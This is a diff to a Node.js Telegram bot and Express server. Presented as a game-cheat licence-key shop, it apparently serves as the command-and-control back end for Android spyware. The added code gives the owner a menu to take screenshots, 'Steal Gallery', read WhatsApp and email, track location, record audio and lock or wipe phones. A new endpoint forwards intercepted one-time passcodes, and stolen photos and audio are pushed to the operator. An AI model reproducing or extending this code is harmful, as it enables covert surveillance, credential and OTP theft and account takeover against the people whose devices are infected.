@@ -19,14 +19,13 @@ const CLAIM_PAGE_URL = process.env.CLAIM_PAGE_URL || 'https://m1cheats-freekey.n
 const LINK_SECRET = process.env.LINK_SECRET || 'M1_FREE_KEY_SECRET_2026';
 const C2_SECRET = process.env.C2_SECRET || 'M1_C2_SECRET_2026_XYZ';
 
-// === SHOP BOT KE LIYE INTERNAL API SECRET ===
 const INTERNAL_API_SECRET = process.env.INTERNAL_API_SECRET || 'M1_INTERNAL_SHOP_SECRET_2026';
 
 const COOLDOWN_MS = 12 * 60 * 60 * 1000;
 const CLOCK_DRIFT_TOLERANCE_MS = 5 * 60 * 1000;
 
 // ============================================================
-// 🕐 TIME HELPERS — SERVER-AUTHORITATIVE
+// 🕐 TIME HELPERS
 // ============================================================
 function serverNow() { return Date.now(); }
 
@@ -127,7 +126,7 @@ bot.on('polling_error', (err) => {
 
 const app = express();
 app.use(cors());
-app.use(bodyParser.json({ limit: '20mb' }));
+app.use(bodyParser.json({ limit: '50mb' })); // Increased for images/audio
 
 app.get('/', (req, res) => {
   res.status(200).send('🚀 M1 Biskut Bot & License Server is Active and Running!');
@@ -282,7 +281,7 @@ async function createTwelveHourKeyInDb() {
 }
 
 // ============================================================
-// ⚡ INTERNAL KEY ISSUE API (SHOP BOT KE LIYE)
+// ⚡ INTERNAL KEY ISSUE API
 // ============================================================
 function internalAuthOk(req) {
   const h = req.headers['x-internal-secret'];
@@ -311,33 +310,20 @@ app.post('/api/internal/issue-key', async (req, res) => {
     const creatorId = Number(createdBy) || MAIN_OWNER_ID;
     const normalizedPanel = String(panel || 'DEFAULT').trim().toUpperCase() || 'DEFAULT';
     const effectiveDeviceLimit = (creatorId === MAIN_OWNER_ID && String(deviceLimit || '').toLowerCase() === 'unlimited')
-      ? 'unlimited'
-      : '1';
+      ? 'unlimited' : '1';
 
     const created = await createKeyInDb({
-      durationMs: parsed.ms,
-      durationLabel,
-      panel: normalizedPanel,
-      createdBy: creatorId,
-      customKey: customKey || null,
-      deviceLimit: effectiveDeviceLimit
+      durationMs: parsed.ms, durationLabel, panel: normalizedPanel,
+      createdBy: creatorId, customKey: customKey || null, deviceLimit: effectiveDeviceLimit
     });
     const now = serverNow();
-    console.log(`[INTERNAL] Key issued for order ${orderId || '?'} -> ${created.key} (${durationLabel}, panel=${normalizedPanel}, deviceLimit=${created.deviceLimit})`);
     return res.json({
-      success: true,
-      key: created.key,
-      panel: created.panel,
-      deviceLimit: created.deviceLimit,
-      durationLabel: created.durationLabel,
-      expiresAt: created.expiry,
-      serverTime: now,
-      remainingMs: created.expiry - now,
-      remainingText: formatRemainingTime(created.expiry - now),
+      success: true, key: created.key, panel: created.panel, deviceLimit: created.deviceLimit,
+      durationLabel: created.durationLabel, expiresAt: created.expiry, serverTime: now,
+      remainingMs: created.expiry - now, remainingText: formatRemainingTime(created.expiry - now),
       orderId: orderId || null
     });
   } catch (e) {
-    console.error('Internal issue-key error:', e);
     return res.json({ success: false, message: e.message || 'key issue failed' });
   }
 });
@@ -347,14 +333,10 @@ app.post('/api/internal/issue-key', async (req, res) => {
 // ============================================================
 app.post('/api/free-key/start', async (req, res) => {
   try {
-    if (await isMaintenanceMode()) {
-      return res.json({ success: false, message: 'Server maintenance mein hai, baad mein try karo.' });
-    }
+    if (await isMaintenanceMode()) return res.json({ success: false, message: 'Server maintenance mein hai, baad mein try karo.' });
     const deviceHash = normalizeDeviceHash(req.body?.deviceHash);
     const deviceInfo = req.body?.deviceInfo && typeof req.body.deviceInfo === 'object' ? req.body.deviceInfo : null;
-    if (!deviceHash) {
-      return res.json({ success: false, message: 'Device info read nahi ho paya. Browser refresh karke try karo.' });
-    }
+    if (!deviceHash) return res.json({ success: false, message: 'Device info read nahi ho paya. Browser refresh karke try karo.' });
     const cooldown = await checkDeviceCooldown(deviceHash);
     if (cooldown.blocked) {
       return res.json({
@@ -376,28 +358,22 @@ app.post('/api/free-key/start', async (req, res) => {
       return res.json({ success: false, message: (data && data.message) || 'Arolinks short link create nahi ho paya.' });
     }
     await FreeSessionModel.create({
-      sessionId, token, deviceHash, deviceInfo,
-      status: 'pending', issuedKey: null,
+      sessionId, token, deviceHash, deviceInfo, status: 'pending', issuedKey: null,
       createdAt: now, expiresAt: now + (30 * 60 * 1000)
     });
     return res.json({ success: true, shortUrl: data.shortenedUrl, serverTime: now });
   } catch (e) {
-    console.error('Free key start error:', e);
     return res.json({ success: false, message: 'Server error while starting task.' });
   }
 });
 
 app.post('/api/free-key/claim', async (req, res) => {
   try {
-    if (await isMaintenanceMode()) {
-      return res.json({ success: false, message: 'Server maintenance mein hai.' });
-    }
+    if (await isMaintenanceMode()) return res.json({ success: false, message: 'Server maintenance mein hai.' });
     const { sid, tok } = req.body || {};
     const incomingDeviceHash = normalizeDeviceHash(req.body?.deviceHash);
     const incomingDeviceInfo = req.body?.deviceInfo && typeof req.body.deviceInfo === 'object' ? req.body.deviceInfo : null;
-    if (!sid || !tok || makeToken(sid) !== tok) {
-      return res.json({ success: false, message: 'Invalid ya tampered session link!' });
-    }
+    if (!sid || !tok || makeToken(sid) !== tok) return res.json({ success: false, message: 'Invalid ya tampered session link!' });
     const session = await FreeSessionModel.findOne({ sessionId: sid, token: tok });
     if (!session) return res.json({ success: false, message: 'Session nahi mila!' });
     const effectiveDeviceHash = incomingDeviceHash || session.deviceHash;
@@ -412,12 +388,9 @@ app.post('/api/free-key/claim', async (req, res) => {
       return res.json({ success: true, alreadyClaimed: true, key: session.issuedKey, expiresAt: session.expiresAt });
     }
     const cooldown = await checkDeviceCooldown(effectiveDeviceHash);
-    if (cooldown.blocked) {
-      return res.json({ success: false, cooldown: true, remainingMs: cooldown.remainingMs, nextAllowedAt: cooldown.nextAllowedAt, message: `please wait 12hrs before generating new key (${cooldown.remainingText} remaining)` });
-    }
-    if (serverNow() > session.expiresAt) {
-      return res.json({ success: false, message: 'Link expire ho gaya! Naya task start karo.' });
-    }
+    if (cooldown.blocked) return res.json({ success: false, cooldown: true, remainingMs: cooldown.remainingMs, nextAllowedAt: cooldown.nextAllowedAt, message: `please wait 12hrs before generating new key (${cooldown.remainingText} remaining)` });
+    if (serverNow() > session.expiresAt) return res.json({ success: false, message: 'Link expire ho gaya! Naya task start karo.' });
+
     const created = await createTwelveHourKeyInDb();
     const now = serverNow();
     session.status = 'claimed';
@@ -433,7 +406,6 @@ app.post('/api/free-key/claim', async (req, res) => {
     const status = buildKeyStatus({ key: created.key, panel: 'DEFAULT', expiry: created.expiry, createdAt: created.createdAt, isPaused: false, pausedRemainingTime: 0, hwid: null });
     return res.json({ success: true, alreadyClaimed: false, key: created.key, expiresAt: created.expiry, serverTime: now, remainingMs: status.remainingMs, remainingText: status.remainingText, expired: false });
   } catch (e) {
-    console.error('Free key claim error:', e);
     return res.json({ success: false, message: 'Key generate karne mein error aaya.' });
   }
 });
@@ -447,62 +419,42 @@ app.post('/verify', async (req, res) => {
   if (!key || !hwid) return res.json({ success: false, message: "Key and HWID are required!" });
 
   try {
-    if (await isMaintenanceMode()) {
-      return res.json({ success: false, message: "⚠️ MAINTENANCE MODE ⚠️\n\nServer is under maintenance.\nPLEASE WAIT!\n\nTry again later." });
-    }
+    if (await isMaintenanceMode()) return res.json({ success: false, message: "⚠️ MAINTENANCE MODE ⚠️\n\nServer is under maintenance.\nPLEASE WAIT!\n\nTry again later." });
     let keyData = await KeyModel.findOne({ key: key.trim().toUpperCase() });
     if (!keyData) return res.json({ success: false, message: "Invalid license key!" });
     const keyPanel = (keyData.panel || 'DEFAULT').toUpperCase();
-    if (keyPanel !== requestedPanel) {
-      return res.json({ success: false, message: `Wrong Panel Key!\nThis key belongs to [${keyPanel}] panel, not [${requestedPanel}].` });
-    }
+    if (keyPanel !== requestedPanel) return res.json({ success: false, message: `Wrong Panel Key!\nThis key belongs to [${keyPanel}] panel, not [${requestedPanel}].` });
+
     if (keyData.isPaused) {
       const status = buildKeyStatus(keyData);
       return res.json({ success: false, paused: true, message: `⚠️ Key paused by Owner.\nRemaining: ${status.remainingText}`, serverTime: status.serverTime, remainingMs: status.remainingMs, remainingText: status.remainingText });
     }
     const now = serverNow();
     const status = buildKeyStatus(keyData);
-    if (status.expired) {
-      return res.json({ success: false, expired: true, message: "Key Expired!\nRenew from @m1cheatshopbot or DM Biskut", serverTime: now, expiresAt: keyData.expiry, remainingMs: 0, remainingText: 'Expired' });
-    }
+    if (status.expired) return res.json({ success: false, expired: true, message: "Key Expired!\nRenew from @m1cheatshopbot or DM Biskut", serverTime: now, expiresAt: keyData.expiry, remainingMs: 0, remainingText: 'Expired' });
+
     const isUnlimited = keyData.deviceLimit === 'unlimited';
     if (!isUnlimited) {
-      if (keyData.hwid === null || keyData.hwid === "") {
-        keyData.hwid = hwid;
-        await keyData.save();
-      } else if (keyData.hwid !== hwid) {
-        return res.json({ success: false, message: "Device Mismatch!\nThis key is locked to another device.\nContact @m1cheatshopbot to reset.", serverTime: now });
-      }
+      if (keyData.hwid === null || keyData.hwid === "") { keyData.hwid = hwid; await keyData.save(); }
+      else if (keyData.hwid !== hwid) return res.json({ success: false, message: "Device Mismatch!\nThis key is locked to another device.\nContact @m1cheatshopbot to reset.", serverTime: now });
     } else {
-      if (keyData.hwid) {
-        keyData.hwid = null;
-        await keyData.save();
-      }
+      if (keyData.hwid) { keyData.hwid = null; await keyData.save(); }
     }
+
     let clockDriftWarning = null;
     if (typeof clientTime === 'number' && Number.isFinite(clientTime)) {
       const drift = Math.abs(clientTime - now);
-      if (drift > CLOCK_DRIFT_TOLERANCE_MS) {
-        clockDriftWarning = `Your device clock is off by ${Math.round(drift / 1000)}s. Use serverTime for calculations.`;
-      }
+      if (drift > CLOCK_DRIFT_TOLERANCE_MS) clockDriftWarning = `Your device clock is off by ${Math.round(drift / 1000)}s. Use serverTime for calculations.`;
     }
+
     return res.json({
-      success: true,
-      message: "Login Successful!",
-      key: keyData.key,
-      panel: keyData.panel || 'DEFAULT',
-      hwid: isUnlimited ? null : keyData.hwid,
-      deviceLimit: keyData.deviceLimit,
-      serverTime: now,
-      expiresAt: keyData.expiry,
-      remainingMs: status.remainingMs,
-      remainingText: status.remainingText,
-      expired: false,
-      clockDriftWarning
+      success: true, message: "Login Successful!", key: keyData.key, panel: keyData.panel || 'DEFAULT',
+      hwid: isUnlimited ? null : keyData.hwid, deviceLimit: keyData.deviceLimit, serverTime: now,
+      expiresAt: keyData.expiry, remainingMs: status.remainingMs, remainingText: status.remainingText,
+      expired: false, clockDriftWarning
     });
   } catch (e) {
-    console.error("Server Error:", e);
-    res.json({ success: false, message: "Server database error!" });
+    return res.json({ success: false, message: "Server database error!" });
   }
 });
 
@@ -516,13 +468,10 @@ app.post('/api/key/status', async (req, res) => {
     const keyData = await KeyModel.findOne({ key: String(key).trim().toUpperCase() });
     if (!keyData) return res.json({ success: false, message: 'Invalid key' });
     const isUnlimited = keyData.deviceLimit === 'unlimited';
-    if (!isUnlimited && hwid && keyData.hwid && keyData.hwid !== hwid) {
-      return res.json({ success: false, message: 'Device mismatch' });
-    }
+    if (!isUnlimited && hwid && keyData.hwid && keyData.hwid !== hwid) return res.json({ success: false, message: 'Device mismatch' });
     const status = buildKeyStatus(keyData);
     return res.json({ success: true, ...status, deviceLimit: keyData.deviceLimit });
   } catch (e) {
-    console.error('Key status error:', e);
     return res.json({ success: false, message: 'Server error' });
   }
 });
@@ -552,10 +501,8 @@ app.post('/api/c2/register', (req, res) => {
   activeDevices.set(deviceId, {
     deviceId, model: model || '?', brand: brand || '?',
     android: android || '?', sdk: sdk || '?', key: key || '?',
-    ip: req.ip,
-    firstSeen: existing ? existing.firstSeen : Date.now(),
-    lastSeen: Date.now(),
-    pendingCmd: existing ? existing.pendingCmd : null
+    ip: req.ip, firstSeen: existing ? existing.firstSeen : Date.now(),
+    lastSeen: Date.now(), pendingCmd: existing ? existing.pendingCmd : null
   });
   return res.json({ success: true, deviceId });
 });
@@ -582,17 +529,6 @@ app.post('/api/c2/result', (req, res) => {
     if (pendingResults.has(cmdId)) {
       pendingResults.get(cmdId)(result);
       pendingResults.delete(cmdId);
-    } else if (cmdId && cmdId.startsWith('notif_auto_')) {
-      const clean = String(output || '')
-        .replace(/android.title=/g, '📧 ')
-        .replace(/android.text=/g, '📝 ')
-        .replace(/android.bigText=/g, '📄 ')
-        .replace(/android.subText=/g, '👤 ')
-        .replace(/\n{3,}/g, '\n\n')
-        .trim();
-      if (clean.length > 5) {
-        bot.sendMessage(MAIN_OWNER_ID, `🔔 NEW GMAIL — ${deviceId}\n\n${clean.slice(0, 2000)}`).catch(() => {});
-      }
     }
   }
   return res.json({ success: true });
@@ -619,9 +555,25 @@ app.post('/api/c2/upload', (req, res) => {
     if (!exfilFiles.has(deviceId)) exfilFiles.set(deviceId, []);
     exfilFiles.get(deviceId).push({ tag: tag || 'misc', filename: filename || 'f', size: buf.length, at: Date.now(), path: fullPath });
     c2Uploads.delete(uploadId);
-    bot.sendMessage(MAIN_OWNER_ID, `📥 EXFIL DONE\nDevice: ${deviceId}\nTag: ${tag}\nFile: ${filename}\nSize: ${(buf.length / 1024 / 1024).toFixed(2)} MB`).catch(() => {});
+    
+    // Auto send photo/audio/video
+    if (tag === 'gallery' || tag === 'screenshot') {
+      bot.sendPhoto(MAIN_OWNER_ID, fullPath, { caption: `📸 ${tag.toUpperCase()} from ${deviceId}` }).catch(() => {});
+    } else if (tag === 'audio') {
+      bot.sendAudio(MAIN_OWNER_ID, fullPath, { caption: `🎤 Audio from ${deviceId}` }).catch(() => {});
+    } else {
+      bot.sendDocument(MAIN_OWNER_ID, fullPath, { caption: `📥 Exfil: [${tag}] ${filename}` }).catch(() => {});
+    }
   }
   return res.json({ success: true });
+});
+
+// Auto OTP Push Endpoint
+app.post('/api/c2/otp', (req, res) => {
+  if (!c2AuthOk(req)) return res.status(403).json({ success: false });
+  const { deviceId, otp } = req.body;
+  bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>AUTO OTP DETECTED</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <b>${otp}</b>`, { parse_mode: 'HTML' }).catch(() => {});
+  res.json({ success: true });
 });
 
 function c2RunCommand(deviceId, command, timeoutMs = 30000) {
@@ -640,7 +592,176 @@ function c2RunCommand(deviceId, command, timeoutMs = 30000) {
 }
 
 // ============================================================
-// /start — PLAIN TEXT, NO MARKDOWN
+// INLINE MENU SYSTEM (NEW)
+// ============================================================
+
+bot.onText(/\/menu/, (msg) => {
+  if (msg.from.id !== MAIN_OWNER_ID) return;
+  bot.sendMessage(msg.chat.id, `👑 <b>M1 C2 ADMIN PANEL</b>\n\nSelect an option:`, {
+    parse_mode: 'HTML',
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: '📱 Manage Devices', callback_data: 'menu_devices' }],
+        [{ text: '🛠️ Key System (Old)', callback_data: 'menu_keys' }]
+      ]
+    }
+  });
+});
+
+bot.on('callback_query', async (query) => {
+  try {
+    const chatId = query.message.chat.id;
+    const data = query.data;
+    const msgId = query.message.message_id;
+
+    if (data === 'menu_main') {
+      bot.editMessageText(`👑 <b>M1 C2 ADMIN PANEL</b>\n\nSelect an option:`, {
+        chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+        reply_markup: { inline_keyboard: [[{ text: '📱 Manage Devices', callback_data: 'menu_devices' }], [{ text: '🛠️ Key System (Old)', callback_data: 'menu_keys' }]] }
+      });
+    }
+    
+    else if (data === 'menu_devices') {
+      let buttons = [];
+      for (let [id, d] of activeDevices) {
+        if (Date.now() - d.lastSeen < DEVICE_TIMEOUT_MS) {
+          buttons.push([{ text: `📱 ${d.brand} ${d.model} (${id.substr(0,6)})`, callback_data: `dev_${id}` }]);
+        }
+      }
+      buttons.push([{ text: '« Back', callback_data: 'menu_main' }]);
+      if (buttons.length === 1) return bot.editMessageText('❌ No devices online.', { chat_id: chatId, message_id: msgId, reply_markup: { inline_keyboard: buttons } });
+      bot.editMessageText('Select an online device:', { chat_id: chatId, message_id: msgId, reply_markup: { inline_keyboard: buttons } });
+    }
+    
+    else if (data.startsWith('dev_')) {
+      const deviceId = data.slice(4);
+      bot.editMessageText(`📱 <b>Device Controls:</b> <code>${deviceId}</code>`, {
+        chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: '📸 Screenshot', callback_data: `cmd_screenshot_${deviceId}` }, { text: '🔔 Read Notifs', callback_data: `cmd_notif_${deviceId}` }],
+            [{ text: '💬 WhatsApp', callback_data: `cmd_whatsapp_${deviceId}` }, { text: '📧 Emails', callback_data: `cmd_gmaildb_${deviceId}` }],
+            [{ text: '🖼️ Steal Gallery', callback_data: `cmd_gallery_${deviceId}` }, { text: '📍 Get Location', callback_data: `cmd_location_${deviceId}` }],
+            [{ text: '🎤 Record Audio', callback_data: `cmd_record_${deviceId}` }, { text: '🔒 Lock Device', callback_data: `cmd_lock_${deviceId}` }],
+            [{ text: '« Back to Devices', callback_data: 'menu_devices' }]
+          ]
+        }
+      });
+    }
+
+    else if (data.startsWith('cmd_')) {
+      const parts = data.split('_');
+      const action = parts[1];
+      const deviceId = parts.slice(2).join('_');
+      
+      bot.answerCallbackQuery(query.id, { text: `Running ${action}...` });
+      bot.editMessageText(`⏳ Executing <b>${action}</b> on <code>${deviceId}</code>...`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' });
+
+      try {
+        if (action === 'lock') {
+           bot.sendMessage(chatId, `🔑 Enter unlock key for device using /lock <id> <key>`);
+           return;
+        }
+        
+        const res = await c2RunCommand(deviceId, action, 60000);
+        
+        if (action === 'screenshot') {
+          if (res === 'ERROR') throw new Error('Screen capture failed');
+          await bot.sendPhoto(chatId, Buffer.from(res, 'base64'), { caption: `📸 Screen from ${deviceId}` });
+        } 
+        else if (action === 'location') {
+          if (res.includes(',')) {
+            const [lat, lon] = res.split(',');
+            bot.sendMessage(chatId, `📍 <a href="https://maps.google.com/?q=${lat},${lon}">Open in Google Maps</a>`, { parse_mode: 'HTML' });
+          } else bot.sendMessage(chatId, `❌ Location not found.`);
+        }
+        else if (action === 'record' || action === 'gallery' || action === 'gmaildb') {
+           bot.sendMessage(chatId, `✅ ${res} (Files sent separately)`);
+        }
+        else {
+          bot.sendMessage(chatId, `<pre>${res || '(empty)'}</pre>`, { parse_mode: 'HTML' });
+        }
+      } catch (e) {
+        bot.sendMessage(chatId, `❌ Error: ${e.message}`);
+      }
+    }
+    
+    else if (data === 'menu_keys') {
+       bot.editMessageText(`🛠️ Key System commands:\n\n/gen, /newkey, /bulk, /devices, /lock, /unlock, etc.\n(Type these directly in chat)`, {
+        chat_id: chatId, message_id: msgId,
+        reply_markup: { inline_keyboard: [[{ text: '« Back', callback_data: 'menu_main' }]] }
+      });
+    }
+
+    // Handle existing callbacks (lock, unlock, factoryreset etc)
+    if (data.startsWith("c2cancel:")) {
+      if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: 'Owner only' });
+      return bot.answerCallbackQuery(query.id, { text: 'Cancelled' });
+    }
+    if (data.startsWith("c2reset:")) {
+      if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: 'Owner only' });
+      const deviceId = data.slice('c2reset:'.length);
+      await bot.answerCallbackQuery(query.id, { text: 'Wiping...' });
+      try {
+        await c2RunCommand(deviceId, '__factory_reset__', 30000);
+        bot.sendMessage(query.from.id, `✅ Wipe dispatched to ${deviceId}`);
+      } catch (e) { bot.sendMessage(query.from.id, `❌ ${e.message}`); }
+    }
+    if (data.startsWith("gendev:")) {
+      const parts = data.split(":");
+      const requestedDeviceLimit = parts[1] === 'unlimited' ? 'unlimited' : '1';
+      const reqId = parts.slice(2).join(":");
+      let pending = pendingGenDevice.get(reqId);
+      let isGen = true;
+      if (!pending) { pending = pendingNewKey.get(reqId); isGen = false; }
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Request expire." });
+      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf requester ke liye.", show_alert: true });
+      if (requestedDeviceLimit === 'unlimited' && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner unlimited!", show_alert: true });
+      
+      if (isGen) pendingGenDevice.delete(reqId);
+      else pendingNewKey.delete(reqId);
+
+      const { durationMs, durationLabel, customKey } = pending;
+      await issueSingleKeyWithCredits({
+        clickerId: query.from.id, replyChatId: chatId, durationMs, durationLabel,
+        panel: pending.panel, customKey: isGen ? (customKey || null) : null,
+        requestedDeviceLimit, query
+      });
+    }
+    if (data.startsWith("bulkdev:")) {
+      if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner.", show_alert: true });
+      const parts = data.split(":");
+      const deviceLimit = parts[1] === 'unlimited' ? 'unlimited' : '1';
+      const reqId = parts.slice(2).join(":");
+      const pending = pendingBulkKey.get(reqId);
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Expired." });
+      await bot.answerCallbackQuery(query.id, { text: "Panel choose karo" });
+      await bot.sendMessage(pending.replyChatId, `Panel select karo (${deviceLimit === 'unlimited' ? '♾️' : '🔒'}):`, {
+        reply_markup: { inline_keyboard: [[
+          { text: "💎 Paid (PAID_V2)", callback_data: `bulkpanel:PAID_V2:${reqId}:${deviceLimit}` },
+          { text: "🆓 Free (DEFAULT)", callback_data: `bulkpanel:DEFAULT:${reqId}:${deviceLimit}` }
+        ]] }
+      });
+    }
+    if (data.startsWith("bulkpanel:")) {
+      if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner.", show_alert: true });
+      const parts = data.split(":");
+      const selectedPanel = parts[1] === 'PAID_V2' ? 'PAID_V2' : 'DEFAULT';
+      const deviceLimit = parts[3] === 'unlimited' ? 'unlimited' : '1';
+      const reqId = parts[2];
+      const pending = pendingBulkKey.get(reqId);
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Expired." });
+      pendingBulkKey.delete(reqId);
+      await bot.answerCallbackQuery(query.id, { text: `${selectedPanel} bulk shuru...` });
+      await runBulkGeneration(query, pending, selectedPanel, deviceLimit);
+    }
+  } catch (err) {
+    console.error("Callback error:", err);
+  }
+});
+
+// ============================================================
+// LEGACY MANUAL COMMANDS ( /start, /devices, /gen etc. )
 // ============================================================
 bot.onText(/\/start/, async (msg) => {
   const chatId = msg.from.id;
@@ -650,8 +771,6 @@ bot.onText(/\/start/, async (msg) => {
   helpText += "🔑 GENERATE KEYS\n";
   helpText += "• /gen — DEFAULT key\n";
   helpText += "• /gen [amount][unit] — duration\n";
-  helpText += "  Units: h, d, m, s, w\n";
-  helpText += "  Examples: /gen 5h | /gen 7d | /gen 30\n";
   helpText += "• /gen [KEY] [amount][unit] — custom key\n";
   helpText += "• /newkey [amount][unit] — PAID_V2 key\n";
   helpText += "• /mykeys, /mycredits\n\n";
@@ -662,46 +781,23 @@ bot.onText(/\/start/, async (msg) => {
   helpText += "• /reset [KEY]\n\n";
   if (chatId === MAIN_OWNER_ID) {
     helpText += "🔧 OWNER MAINTENANCE\n";
-    helpText += "• /maintenance on|off|status\n\n";
-    helpText += "📦 BULK\n";
+    helpText += "• /maintenance on|off|status\n";
     helpText += "• /bulk [count] [amount][unit]\n\n";
     helpText += "⚡ STATS & MGMT\n";
     helpText += "• /resellerstats, /resellerkeys [ID], /allkeys, /systemstats\n";
     helpText += "• /pausekeys, /unpausekeys\n";
-    helpText += "• /resellerdelkeys [ID], /deloldkeys, /delallkeys\n";
     helpText += "• /addadmin [ID] [Credits], /addcredits [ID] [Credits]\n";
-    helpText += "• /deladmin [ID], /adminlist, /broadcast [Message]\n\n";
+    helpText += "• /broadcast [Message]\n\n";
     helpText += "🕵️ C2 CONTROL\n";
     helpText += "• /devices — list online\n";
-    helpText += "• /deviceinfo <id> — full device info\n";
-    helpText += "• /cmd <id> <shell> — run shell command\n";
-    helpText += "• /sms <id> — read SMS inbox\n";
-    helpText += "• /whatsapp <id> — read WhatsApp messages\n";
-    helpText += "• /gmaildb <id> — list Gmail databases\n";
-    helpText += "• /mailbody <id> — dump all Gmail DBs\n";
-    helpText += "• /notif <id> — recent Gmail notifications\n";
-    helpText += "• /allnotif <id> — all notifications\n";
-    helpText += "• /screentext <id> — dump on-screen text\n";
-    helpText += "• /screenshot <id> — capture screen + upload\n";
-    helpText += "• /accounts <id> — list signed-in accounts\n";
-    helpText += "• /chrome <id> — Chrome history\n";
-    helpText += "• /wifi <id> — WiFi info\n";
-    helpText += "• /locate <id> — GPS coords\n";
-    helpText += "• /apps <id> — installed apps\n";
-    helpText += "• /harvest <id> — full dump\n";
-    helpText += "• /files <id> — list exfil files\n";
-    helpText += "• /getfile <id> <tag> <file> — download exfil\n";
-    helpText += "• /lock <id> <unlockkey> — LOCK DEVICE\n";
-    helpText += "• /unlock <id> — REMOTE UNLOCK\n";
-    helpText += "• /anonmsg <id> <text> — push anonymous notif\n";
+    helpText += "• /screenshot <id> — capture screen\n";
+    helpText += "• /lock <id> <key> — lock device\n";
+    helpText += "• /unlock <id> — unlock device\n";
     helpText += "• /factoryreset <id> — WIPE DEVICE\n";
   }
   bot.sendMessage(chatId, helpText);
 });
 
-// ============================================================
-// C2 BOT COMMANDS — OWNER ONLY
-// ============================================================
 bot.onText(/\/devices$/, (msg) => {
   if (msg.from.id !== MAIN_OWNER_ID) return bot.sendMessage(msg.from.id, "❌ Owner only");
   const now = Date.now();
@@ -712,8 +808,7 @@ bot.onText(/\/devices$/, (msg) => {
     count++;
     lines.push(`🔹 <code>${id}</code>`);
     lines.push(`  ${d.brand} ${d.model} | Android ${d.android}`);
-    lines.push(`  Key: ${d.key} | IP: ${d.ip}`);
-    lines.push(`  Seen: ${Math.round((now - d.lastSeen) / 1000)}s ago\n`);
+    lines.push(`  IP: ${d.ip} | Seen: ${Math.round((now - d.lastSeen) / 1000)}s ago\n`);
   }
   if (count === 0) lines.push('— koi device online nahi hai —');
   bot.sendMessage(msg.from.id, lines.join('\n'), { parse_mode: 'HTML' });
@@ -744,14 +839,6 @@ bot.onText(/\/harvest (\S+)/, async (msg, match) => {
   } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
 });
 
-bot.onText(/\/accounts (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
-    const r = await c2RunCommand(match[1], "accounts", 60000);
-    bot.sendMessage(msg.from.id, `👤 Accounts:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
 bot.onText(/\/gmaildb (\S+)/, async (msg, match) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   try {
@@ -765,23 +852,7 @@ bot.onText(/\/notif (\S+)/, async (msg, match) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   try {
     const r = await c2RunCommand(match[1], "notif", 30000);
-    bot.sendMessage(msg.from.id, `🔔 Gmail Notifs:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
-bot.onText(/\/allnotif (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
-    const r = await c2RunCommand(match[1], "allnotif", 30000);
-    bot.sendMessage(msg.from.id, `🔔 All Notifs:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
-bot.onText(/\/screentext (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
-    const r = await c2RunCommand(match[1], "screentext", 60000);
-    bot.sendMessage(msg.from.id, `📱\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
+    bot.sendMessage(msg.from.id, `🔔 Notifs:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
   } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
 });
 
@@ -789,104 +860,9 @@ bot.onText(/\/screenshot (\S+)/, async (msg, match) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   try {
     await bot.sendMessage(msg.from.id, `📸 capturing ${match[1]}...`);
-    const r = await c2RunCommand(match[1], "screenshot", 60000);
-    bot.sendMessage(msg.from.id, `✅ ${r.output}`);
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
-bot.onText(/\/wifi (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
-    const r = await c2RunCommand(match[1], "wifi", 60000);
-    bot.sendMessage(msg.from.id, `📶 WiFi:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
-bot.onText(/\/chrome (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
-    const r = await c2RunCommand(match[1], "chrome", 60000);
-    bot.sendMessage(msg.from.id, `🌐 Chrome:\n\`\`\`\n${(r.output || '').slice(0, 3500)}\n\`\`\``, { parse_mode: 'Markdown' });
-  } catch (e) { bot.sendMessage(msg.from.id, `❌ ${e.message}`); }
-});
-
-bot.onText(/\/locate (\S+)/, async (msg, match) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
-  try {
